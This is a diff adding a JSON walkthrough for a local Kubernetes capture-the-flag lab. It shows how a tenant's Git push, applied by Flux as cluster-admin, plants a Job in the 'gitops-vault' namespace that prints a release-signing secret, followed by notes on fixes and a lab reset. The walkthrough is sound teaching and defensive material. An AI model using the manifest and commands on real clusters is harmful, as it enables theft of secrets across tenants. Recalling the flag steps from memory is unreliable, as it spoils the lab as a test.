@@ -1,0 +1,46 @@
+[
+  {
+    "title": "Check you are on the lab cluster",
+    "cmd": "kubectl config current-context",
+    "explain": "Must print `kind-seclab`. If it prints anything else (or an error), run `export KUBECONFIG=\"$PWD/.lab/kubeconfig-local\"` from the project folder first; every new terminal needs this again. You will need three terminals (Gitea tunnel, Argo CD tunnel, work); export `KUBECONFIG` in each."
+  },
+  {
+    "title": "Confirm the weakness on the cluster side",
+    "cmd": "kubectl get kustomizations.kustomize.toolkit.fluxcd.io -n gitops-team -o custom-columns='NAME:.metadata.name,PATH:.spec.path,SA:.spec.serviceAccountName'",
+    "explain": "`team-web ./apps <none>`: no ServiceAccount, so Flux applies this tenant's commits as cluster-admin. If `SA` shows `gitops-team-deployer`, a previous run's Fix 1 is still in place: run `./setup.sh --scenario k8s-14-gitops-attack-paths-flux-and-argo-cd`."
+  },
+  {
+    "title": "Open the Gitea tunnel (terminal 1)",
+    "cmd": "kubectl -n platform port-forward --address 127.0.0.1 svc/gitea 3001:3000",
+    "explain": "Leave it running. Note the namespace `platform`: without `-n` you get `services \"gitea\" not found`."
+  },
+  {
+    "title": "Clone as gitops-dev (terminal 2)",
+    "cmd": "GITEA_PASS='<gitops-dev password from lab step 4>'\nrm -rf /tmp/gitops-team-web\ngit clone -q -c credential.helper= \"http://gitops-dev:$GITEA_PASS@127.0.0.1:3001/gitops-fleet/team-web.git\" /tmp/gitops-team-web\ngit -C /tmp/gitops-team-web log --oneline",
+    "explain": "Use the gitops-dev login given in lab step 4. `Authentication failed` means a wrong password; `Connection refused` means the tunnel in terminal 1 stopped."
+  },
+  {
+    "title": "Commit and push a Job into gitops-vault",
+    "cmd": "cat > /tmp/gitops-team-web/apps/web/gitops-proof.yaml <<'EOF'\napiVersion: batch/v1\nkind: Job\nmetadata:\n  name: gitops-proof\n  namespace: gitops-vault\nspec:\n  backoffLimit: 0\n  template:\n    spec:\n      restartPolicy: Never\n      containers:\n        - name: proof\n          image: docker.io/library/alpine:3.23\n          imagePullPolicy: IfNotPresent\n          command: [\"sh\", \"-c\", \"echo \\\"release-signing token: $TOKEN\\\"\"]\n          env:\n            - name: TOKEN\n              valueFrom:\n                secretKeyRef:\n                  name: release-signing\n                  key: token\nEOF\ngit -C /tmp/gitops-team-web add apps/web/gitops-proof.yaml\ngit -C /tmp/gitops-team-web -c user.name=gitops-dev -c user.email=gitops-dev@lab.invalid commit -q -m \"web: add health check job\"\ngit -C /tmp/gitops-team-web push -q origin main && git -C /tmp/gitops-team-web log --oneline -1",
+    "explain": "The only unusual thing is `namespace: gitops-vault`. A push rejected with `protected` means Fix 3's branch protection from an earlier run is still on; reset the scenario with setup.sh."
+  },
+  {
+    "title": "Wait for Flux and read the Job's log",
+    "cmd": "kubectl -n gitops-vault wait --for=create job/gitops-proof --timeout=180s\nkubectl -n gitops-vault wait --for=condition=complete job/gitops-proof --timeout=120s\nkubectl -n gitops-vault logs job/gitops-proof",
+    "explain": "The log line `release-signing token: CSL{...}` holds the flag: submit only the CSL{...} part. Flux polls on an interval, so a 1–3 minute wait is normal; `--for=create` needs kubectl 1.31 or newer (otherwise loop on `kubectl -n gitops-vault get job gitops-proof`)."
+  },
+  {
+    "title": "Record who applied it",
+    "cmd": "kubectl -n gitops-vault get job gitops-proof -o jsonpath='{.metadata.labels}{\"\\n\"}{.metadata.managedFields[*].manager}{\"\\n\"}'",
+    "explain": "Labels from the `team-web` Kustomization and manager `kustomize-controller`: the cluster, not you, created it. That is the evidence that Git write access equals cluster-admin."
+  },
+  {
+    "title": "Argo CD review and the fixes",
+    "explain": "Work through lab steps 9–16: the default AppProject allows any repo, destination and kind; Fix 1 sets `serviceAccountName: gitops-team-deployer` on the Kustomization (the same commit then fails with `Forbidden`), Fix 2 a dedicated AppProject, Fix 3 branch protection with signed commits. The Argo CD steps use the admin password in a shell variable only: never print it or put it in a report."
+  },
+  {
+    "title": "Put the lab back",
+    "cmd": "./setup.sh --scenario k8s-14-gitops-attack-paths-flux-and-argo-cd\nrm -rf /tmp/gitops-team-web",
+    "explain": "Resets Flux, Argo CD and Gitea in one go (lab step 17 does the same by hand) and deletes the clone, whose `.git/config` stores the password. Stop both port-forwards with Ctrl-C."
+  }
+]
